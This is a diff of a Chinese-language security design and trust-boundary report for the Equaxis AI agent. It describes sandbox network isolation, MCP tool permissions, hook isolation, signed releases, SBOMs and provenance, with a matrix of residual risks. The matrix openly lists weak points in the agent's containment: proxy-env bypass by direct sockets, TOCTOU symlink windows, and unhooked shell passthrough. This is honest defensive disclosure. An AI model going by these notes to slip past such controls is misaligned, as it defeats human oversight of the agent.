+  - **Linux `--unshare-net` + UDS 过滤代理白名单桥接（`kernel-allowlist`）**：为解决以往 `allowlist`/`loopback` 仅靠 `HTTP_PROXY` 环境变量约束、可被进程直接创建外联 Socket 绕过的问题，Milestone 11 在 Linux `bwrap` 可用环境下采用 `--unshare-net` 切断沙箱命名空间全部外部网络栈，仅通过 `--bind` 挂载宿主侧 `0o600` 权限 Unix Domain Socket 过滤代理通道至沙箱内部转发器；沙箱内任意未走代理的直连 IP Socket 将被 Linux 内核直接以 `ENETUNREACH` 阻断，而经本地代理转发的请求仍受宿主侧域名白名单与 DNS Pinning / SSRF 过滤器校验；若宿主缺少 `bwrap` 或无法创建用户网络命名空间，则透明回退并如实上报 `networkEnforcedByKernel: false, networkIsolationMode: "proxy-env"`。
+  - **Windows WFP AppContainer SID 过滤先决条件诚实评估**：在 Windows 上，实现与 Linux `kernel-allowlist` 对等的内核级白名单隔离（即通过 Windows Filtering Platform `FWPM_CONDITION_ALE_PACKAGE_ID` 按 AppContainer SID 放行本地代理端口并阻断其它出网）依赖运行中的 Base Filtering Engine（BFE）服务及**管理员提权令牌（`TokenElevation`）**调用 WFP 管理 API 写入过滤规则；在普通非管理员桌面进程权限下，WFP 规则无法动态注入。因此 Milestone 11 在 `windows_sandbox.rs` 与 `probe.mjs` / `windows-sandbox.mjs` 中新增对 `TokenElevation` 与 BFE/WFP 先决条件的只读探测评估，对于未提权的 Windows `allowlist` / `loopback` 会话严格诚实标注 `networkEnforcedByKernel: false, networkIsolationMode: "proxy-env"`，**杜绝任何越权虚标**。
 
-### 6. 1.0 发行签名门禁与 SHA-256 增量自动更新防线（Issue #73，本批）
+### 6. 命令策略、MCP 按工具权限、Hooks 隔离与 Desktop 沙箱边界
 
-- **三端多架构构建与条件式代码签名（`desktop/package.json`、`.github/workflows/release.yml`、`desktop/scripts/stage-package.mjs`）**：
-  - Windows `x64` + `arm64`（NSIS/ZIP + `verifyUpdateCodeSignature: true` + `aarch64-pc-windows-msvc` 交叉编译）、macOS `universal`（`lipo -create` 合成通用原生二进制 + `hardenedRuntime: true`、`gatekeeperAssess: false`）、Linux `x64` `AppImage` 与 GitHub Releases `publish` 通道；
-  - 移除静态写死的 `CSC_IDENTITY_AUTO_DISCOVERY: "false"`，按 `WIN_CSC_LINK` / `CSC_LINK` / `APPLE_ID` / `APPLE_API_KEY` 注入状态自动启用正式代码签名与 Apple 公证；未配置 Secret 时安全降级并输出 `[signing-audit]` 审计告警；
-  - `stage-package.mjs` 内置 PE（`0x8664` / `0xAA64`）、Mach-O（Fat Universal / 单架构）及 ELF 头识别，防止交叉打包期原生二进制架构错配；
-  - `publish-release` 独立下载各端工件合并生成覆盖双架构的 Windows `latest.yml`，计算全量 `SHA256SUMS.txt` 并经 `desktop/scripts/verify-release-signing.mjs --mode release` 门禁验证后方可发布。
-- **增量自动更新客户端防线（`desktop/src/main/auto-updater.ts`）**：
-  - **可信源与抗 SSRF**：强制 HTTPS（443 端口），仅放行 `github.com/6Riemann9/equaxis-agent/releases/...`、`api.github.com/repos/6Riemann9/equaxis-agent/releases...` 及 GitHub Releases 官方 CDN 域名，禁止 IP 字面量与内网域名，每跳重定向强制手动校验并通过 `assertPublicDnsResolution` 阻断内网/云元数据 IP；
-  - **严格 SemVer 防降级与通道隔离**：`stable` 通道拒绝所有 prerelease 版本，`beta` 通道放行 `-beta.*`/`-rc.*`，`assertNoDowngrade` 按 SemVer 2.0.0 优先级严格拦截任意降级企图（`ERR_DOWNGRADE_BLOCKED`）；
-  - **差分块校验与双摘要验证**：解析 `latest*.yml` 拒绝文件名路径穿越；支持结合 `.blockmap` 分块增量 `Range` 下载并在写入前逐块比对 `computeBlockChecksum`（拦截块篡改 `ERR_DELTA_BLOCK_MISMATCH`）；重组/下载完成后必须通过 `crypto.timingSafeEqual` 的 **SHA-512（`latest*.yml`）+ SHA-256（`SHA256SUMS.txt`）+ 文件大小** 全部核验才原子落盘，否则即刻销毁临时文件。
+- **Connectors（MCP）按工具 4 层权限策略（PR #62：`src/policy.mjs`、`desktop/src/main/desktop-extras.ts`）**：严格执行 **精确工具级（`server:tool`）> Server 级（`server`）> 通配符（`server:*`）> 类别映射** 优先级裁决 `Allow / Ask / Block`，且 `protectedPaths`、高风险 Bash 审批与裸密钥拦截不可被工具白名单覆盖。
+- **Hooks 五大生命周期受控超时隔离（PR #69 / PR #90：`src/hooks-engine.mjs`）**：`SessionStart`、`UserPromptSubmit`、`PreToolUse`、`PostToolUse`、`SessionShutdown` 经 `validateHooksConfig` 白名单校验、参数化 `spawn(..., { shell: false })`、`clampHookTimeout`（`[500, 60000]` ms）与 `killProcessTree` 强杀、`buildSanitizedEnv` 脱敏及 `PreToolUse` fail-closed 阻断执行。
+- **MCP Apps（`ui://`）严格 CSP 沙箱渲染（PR #68 / PR #88）**：强制仅放行 `ui://` 与 `512 KB` 以内 HTML，隔离 `<iframe sandbox="allow-scripts">` 禁用 `allow-same-origin`、`allow-top-navigation`、`allow-popups` 与 `allow-forms`，注入 `MCP_APP_STRICT_CSP`（`connect-src 'none'; frame-ancestors 'none'`），并校验 `event.source` 与每挂载随机 `nonce`。
+- **Desktop 单源 RPC、渲染分包、Teleport、SSH 与受控自动化（PR #43–#100）**：`desktop/src/shared/rpc/registry.ts` 单源契约校验；`desktop/vite.config.ts` 按需拆包与 Shiki 惰性加载至主包 gzip < 250 KB（PR #100）；Teleport 独占锁 + `seq` 防双写与密钥剥离；SSH `-` 选项拦截 + 强制 `127.0.0.1` 隧道；定时任务与 `/autofix-pr` 强制 Worktree 隔离与成本/轮数熔断。
+
+### 7. 发行签名门禁、CycloneDX 1.5 SBOM 与构建来源证明防线（v1.0–v1.4 · PR #83 / Issue #106）
+
+- **CycloneDX 1.5 零依赖确定性 SBOM（Issue #106：`scripts/generate-sbom.mjs`）**：
+  - 零外部依赖纯 Node ESM 实现，动态解析根 `package.json` + `package-lock.json`、`desktop/package.json` + `desktop/package-lock.json` 与 `crates/equaxis-native/Cargo.toml` + `crates/equaxis-native/Cargo.lock`，首先执行三端 SemVer 版本对齐门禁；
+  - 确定性生成 `equaxis-agent-<ver>.cdx.json`（npm 包清单，含完整 `pkg:npm/...` scoped `%40` 规范 PURL 与 SHA-512 摘要）与桌面聚合 `equaxis-desktop-<ver>.cdx.json`（汇聚 Desktop Electron npm、内嵌运行时生产依赖及 Rust `equaxis-native` 全部 Cargo crates `pkg:cargo/...` PURL 与 SHA-256 摘要，完整保留多版本 crate 依赖边无 `bom-ref` 冲突）；
+  - 采用内容寻址 UUIDv5 `serialNumber` 与确定性提交时间戳，保证跨 Windows/macOS/Linux 构建机输出字节级完全一致，并在生成与 `--verify` 阶段执行 `scanSbomForLeaks` 严防宿主机绝对路径（`C:\...`、`/home/...`、`/Users/...`）或密钥特征泄漏；`--verify` 同步对照仓库当前锁文件拦截任意组件/摘要/版本号/依赖图篡改。
+- **SLSA Build Provenance、OIDC 最小权限隔离与发布态门禁（`.github/workflows/release.yml`、`desktop/scripts/verify-release-signing.mjs`）**：
+  - `release.yml` **顶层严格维持 `permissions: { contents: read }` 最小权限**，绝不在工作流顶层开启任何写权限；
+  - `verify-and-pack` 生成并 `--verify` 校验 `equaxis-agent-${VERSION}.cdx.json` 后与 `.tgz` 一并打入 `release-npm-tarball`；`build-desktop` 各矩阵节点生成并 `--verify` 桌面聚合 `equaxis-desktop-${VERSION}.cdx.json`；
+  - `publish-release` 仅在 job 级申请 `contents: write`、`id-token: write` 与 `attestations: write`，合并矩阵产物时强校验各端生成 `.cdx.json` 字节级一致（存在非确定性漂移立即阻断发布），将全部 `.cdx.json` 纳入 `SHA256SUMS.txt` 并经 `verify-release-signing.mjs --mode release` 校核后，调用 `actions/attest-build-provenance@v2` 为桌面安装包（`.exe`/`.zip`/`.dmg`/`.AppImage`）、4 路原生二进制（`equaxis-native-*`）、npm tarball（`.tgz`）与两份 CycloneDX SBOM（`.cdx.json`）签发 GitHub SLSA 构建来源证明；
+  - `publish-npm` 仅在 job 级申请 `id-token: write`，以 `npm publish ... --provenance --access public` 绑定 OIDC 来源证明发布；
+  - **条件签名硬门禁与客户端更新校验**：正式稳定 Tag（`vX.Y.Z`）缺失 Windows/macOS 签名或 Apple 公证凭据时执行 fail-closed 阻断（`-rc` 预发布与演练告警降级）；客户端 `desktop/src/main/auto-updater.ts` 保持 HTTPS + GitHub 可信源、每跳公网 DNS 校验、SemVer 严格防降级与 `.blockmap` 分块 + SHA-512/SHA-256 双摘要验证。
 
 ---
 
-## 三、诚实信任边界与平台差异声明
+## 三、v1.4 诚实信任边界与逐条复审矩阵
 
-> **核心原则：不同隔离后端与发布流水线配置提供的系统级强制力存在本质差异，Equaxis 按真实能力如实上报，绝不将应用层/软约束或未签名产物虚标为强隔离或已公证信任。**
+> **核心原则：Equaxis 按系统真实强制力逐层披露安全边界，任何依赖条件、提权前提或外部基础设施约束均如实列明，绝不虚标。**
 
-1. **跨平台内核网络隔离边界**：
-   - **真内核级断网（`network = "none"`）**：在 Linux `bwrap --unshare-net`、macOS Seatbelt `(deny network*)`、OCI `--network=none` 下由操作系统内核阻断一切外联 TCP/UDP/Socket；在 Windows 上，需启用基于 **AppContainer 零网络能力 SID** 的 `windows-appcontainer` 后端（Issue #71 基线）方具备内核级断网能力，原有纯 `windows-restricted-token`（Restricted Token + Low IL + NTFS ACL + Job Object）仅隔离文件系统、桌面与进程资源。
-   - **应用/环境变量软约束（`allowlist` / `loopback`）**：依赖注入 `HTTP_PROXY` / `HTTPS_PROXY` 指向本地过滤代理。不尊重代理变量的进程或直连原始 Socket 调用不会受该环境变量限制（除非配合外部容器网络策略/宿主防火墙）。
-   - **`host` / `worktree` / `ssh`**：`host` 与 `worktree` 无文件系统内核隔离；`ssh` 执行与文件边界依赖远端主机权限模型与 SSH 账户最小权限配置。
-2. **Web Crawler 与本地服务 DNS Rebinding 边界（v1.0 更新）**：
-   - `packages/sandbox/network-proxy.mjs` 与 `src/web-crawler.mjs`（PR #46 起）均已完成 **DNS 解析校验 + Socket/Request 建连期 IP Pinning**，原 v0.6.0 报告记录的 `web-crawler` `fetch` 层微秒级 TOCTOU 窗口已关闭；`desktop/src/main/auto-updater.ts` 同样执行每次与每跳重定向的公网 DNS 校验。
-3. **代码签名与 Apple 公证 Secret 依赖边界**：
-   - 当仓库尚未配置 `WIN_CSC_LINK`、`CSC_LINK`、`APPLE_API_KEY` / `APPLE_ID` 时，CI 发布流水线会输出 `::warning::[signing-audit]` 告警并降级生成 unsigned 安装包，Windows/macOS 终端首次运行可能触发 SmartScreen 或 Gatekeeper 拦截，且 `verifyUpdateCodeSignature` 无法绑定商业代码签名主体；此时跨传输完整性仍受 `SHA256SUMS.txt` 与 `latest*.yml` SHA-512 校验保护，正式公开分发前需注入完整签名与公证 Secret。
-4. **Shell 词法规则解析边界**：
-   - `src/policy.mjs` 与 `src/shell-allowlist.mjs` 采用引号状态机与确定性规则匹配，而非完整 POSIX Bash / PowerShell / CMD AST 解释器；深层动态拼接或运行时解码执行仍需依赖人工审批或高隔离 `os-sandbox` / `container` 后端兜底。
-   - 用户在 Pi TUI 中手动输入的 `!` / `!!` 直通 Shell 不经过 LLM `tool_call` 策略钩子。
-5. **同机恶意并发文件 TOCTOU**：
-   - `resolveSafeRealPath` 等路径守卫可有效拦截既有及悬空符号链接/junction 逃逸，但无法替代跨进程恶意篡改目录时的内核目录只读权限或 `O_NOFOLLOW` 原语；对高风险/不可信负载应启用 `os-sandbox` 或 `container` 后端。
+### 1. 原第三节 1–5 条信任边界复审对照矩阵
+
+| 序号 | 信任边界条目 | v1.0 原始边界 | v1.4 复审变化（演进依据） | 风险边界是否缩小 | v1.4 剩余客观边界（诚实声明） |
+|---|---|---|---|---|---|
+| **1** | **跨平台内核网络与文件系统隔离边界** | `network="none"` 在 Linux `bwrap`、macOS Seatbelt、OCI 与 Windows `windows-appcontainer`（Issue #71/#78）实现真内核断网；`allowlist`/`loopback` 在全平台均为 `HTTP_PROXY` 环境变量软约束（`proxy-env`）；`host`/`worktree`/`ssh` 无文件内核隔离。 | Milestone 11（Issue #105）在 Linux 引入 `bwrap --unshare-net` + `0o600` UDS 过滤代理桥接（`kernel-allowlist`）阻断直连外网 Socket；Windows 完成 WFP `FWPM_CONDITION_ALE_PACKAGE_ID` + `TokenElevation` / BFE 先决条件诚实探测评估，非管理员桌面态继续标记 `proxy-env`。 | **部分缩小**（Linux 白名单通道由软约束收敛为命名空间级内核隔离；Windows / SSH 保持诚实不虚标） | 1. 非提权 Windows 桌面会话下 `allowlist`/`loopback` 无法注入 WFP 内核过滤规则，仍属 `proxy-env` 软约束（不尊重代理环境变量的原语可直连外网）；<br>2. Linux 若无 `bwrap` 或禁用 user/net namespace 时降级为 `proxy-env`；<br>3. `host`/`worktree` 无文件系统内核隔离，`ssh` 依赖远端 OS 账号最小权限。 |
+| **2** | **Web Crawler 与本地控制面 DNS Rebinding / CSRF 边界** | `network-proxy.mjs` 与 `src/web-crawler.mjs` 完成 DNS 校验 + 连接期 IP Pinning；`auto-updater.ts` 每跳校验公网 DNS。 | PR #96 / #101 加固常驻 `hub-daemon.mjs` 与桌面 `bridge-server.ts`：强绑定 `127.0.0.1`、强制 `Host`/`Origin`/`Sec-Fetch-Site` 防 Rebinding 与 CSRF、`hub.token`（`0o600`）仅允许请求头（`hub-daemon` 拒绝 `?token=` 查询串）并通过 SHA-256 + `timingSafeEqual` 比对、引入 `EventCursorRingBuffer` 单调游标防断层错乱。 | **进一步缩小**（本地 HTTP/WS 控制面与常驻守护通道完成同级别抗 Rebinding/CSRF/凭据泄漏收口） | 1. 同机同用户运行权限下的其它本地进程仍可读取 `~/.equaxis/hub/hub.token` 或访问本地已授权回环服务；<br>2. 外部 HTTPS 目标仍依赖公网 PKI CA 链及 TLS 校验（已强制 `rejectUnauthorized: true`）。 |
+| **3** | **代码签名、Apple 公证 Secret 与构建供应链信任边界** | 缺少 `WIN_CSC_LINK`/`CSC_LINK`/`APPLE_API_KEY` 时 `-rc` 与演练降级为 unsigned 安装包并触发 SmartScreen / Gatekeeper 提示；依赖 `SHA256SUMS.txt` 与 `latest*.yml` SHA-512 校验完整性。 | Issue #106 新增零依赖 CycloneDX 1.5 SBOM（`equaxis-agent-*.cdx.json` + 桌面聚合 `equaxis-desktop-*.cdx.json` 含 Rust crates）、`--verify` 篡改与防路径泄漏门禁、顶层保持 `contents: read`、job 级 OIDC `actions/attest-build-provenance@v2` 与 `npm publish --provenance` 并纳入 `SHA256SUMS.txt` 与 `--mode release` 硬校验。 | **供应链层显著缩小**（产物成分可审计、构建来源可由 OIDC/Sigstore 独立核验；终端签名仍取决于 Secret 注入） | 1. 仓库尚未配置商业代码签名与 Apple 公证 Secret 时，`-rc`/演练产出仍为 unsigned 包，SmartScreen/Gatekeeper 拦截与 `verifyUpdateCodeSignature` 发布者校验需待稳定 Tag 发布前注入 Secret 后兑现；<br>2. `actions/attest-build-provenance@v2` 与 `npm publish --provenance` 依赖 GitHub Actions OIDC 与 Sigstore 透明度日志可用性；若根 `package.json` 未声明匹配的 `repository` 元数据或未配置 `NPM_TOKEN`，npm provenance 发布将跳过或受 registry 策略校验阻断。 |
+| **4** | **Shell 词法规则解析与审批防混淆边界** | `src/policy.mjs` 与 `src/shell-allowlist.mjs` 基于引号状态机规则匹配而非完整 AST；Pi TUI `!`/`!!` 不经过 LLM `tool_call` 钩子。 | PR #102 上线零依赖递归下降 Bash/PowerShell AST 引擎 `src/shell-ast.mjs` 并切换为默认策略实现（`parseError` fail-closed 拦截、还原 PowerShell 反引号与解码 `-EncodedCommand`），实测 `eval:bench` 34 样本 `FP=0 / FN=0`；PR #95 上线 `#protocol/approval-events` 移除 `pi-rpc-adapter.ts` 脆性正则审批解析主路径。 | **大幅缩小**（语法混淆、引号逃逸与提权审批混淆主路径已关闭） | 1. 静态 AST 无法在运行前展开依赖外部文件/动态变量内容的多跳求值（如从外部文件读入脚本再 `eval`，此类构造已由 AST 统一判为高风险交由审批或沙箱兜底）；<br>2. 用户在 Pi TUI 中主动触发的 `!` / `!!` 直通 Shell 仍按设计边界不经过 LLM `tool_call` 策略钩子。 |
+| **5** | **同机恶意并发文件 TOCTOU 边界** | `resolveSafeRealPath` 可捕获已有及悬空 symlink/junction 逃逸，但用户态检查不能替代内核只读锁与 `O_NOFOLLOW`。 | Windows 原生沙箱（`windows_sandbox.rs`）持续使用 `FILE_FLAG_OPEN_REPARSE_POINT` 句柄级路径校验与 `DENY_ACCESS` ACL；用户态 `path-safety.mjs` 维持逐段 `lstatSync` + 40 层 `readlinkSync` 防护。 | **基本持平**（OS 沙箱内由内核 ACL 兜底，非沙箱 `host` 模式保持既有用户态边界） | 同机存在同权限恶意进程并发篡改父目录软链接时，未开启 `os-sandbox`/`container` 的 Node 用户态操作在 `lstat` 与后续 I/O 之间仍存在理论时间窗口；不可信工作负载须强制启用 `os-sandbox` 或 `container`。 |
+
+### 2. 推荐生产部署安全基线
+
+1. **执行层最小权限**：对不可信代码库或外部自动化任务，优先使用 `os-sandbox`（Linux 启用 `bwrap` + `--unshare-net` / UDS 过滤桥；Windows `network="none"` 启用 `windows-appcontainer`）或无特权 `container` 后端，并将高风险操作策略维持 `enforce` 模式。
+2. **发布与供应链核验**：推送正式稳定 Tag `vX.Y.Z` 前须完整配置代码签名与公证 Secrets；消费端与运维在部署前应依次执行 `SHA256SUMS.txt` 哈希比对、`node scripts/generate-sbom.mjs --verify`、`gh attestation verify` 与 `npm audit signatures` 全链路核验（操作细则见 [RELEASE_ENGINEERING.md](./RELEASE_ENGINEERING.md)）。
